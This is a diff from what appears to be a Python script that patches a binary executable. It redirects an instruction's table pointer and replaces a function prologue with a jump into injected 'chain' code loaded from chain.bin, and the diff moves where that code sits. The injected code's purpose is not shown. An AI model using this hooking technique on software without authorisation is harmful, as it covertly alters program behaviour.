@@ -100,7 +100,7 @@ def tabfor(sub): return b''.join(struct.pack('<Q',p) for p in ptrs+[sts[i]+P for
 lb=L[0x8f6b954][1]; assert lb[6:9]==bytes.fromhex('488d1d'),lb[6:9].hex()
 STOCK_DISP=lb[9:13]; NEW_DISP=struct.pack('<i',TAB-(0x8f6b954+6+7))
 # lookup cave: not-found path jumps to the chain code (13 bytes at 0x8f6b8b1; stock = original prologue + jmp back)
-chain=open('chain.bin','rb').read(); CH=0x8f6b992
+chain=open('chain.bin','rb').read(); CH=0x8f6b500
 cv=L[0x8f6b880][1]; off=0x8f6b8b1-0x8f6b880
 STOCK_J=cv[off:off+13]; assert STOCK_J==bytes.fromhex('554889e541574156e98afafff8'),STOCK_J.hex()
 NEW_J=b'\xe9'+struct.pack('<i',CH-(0x8f6b8b1+5))+b'\x90'*8
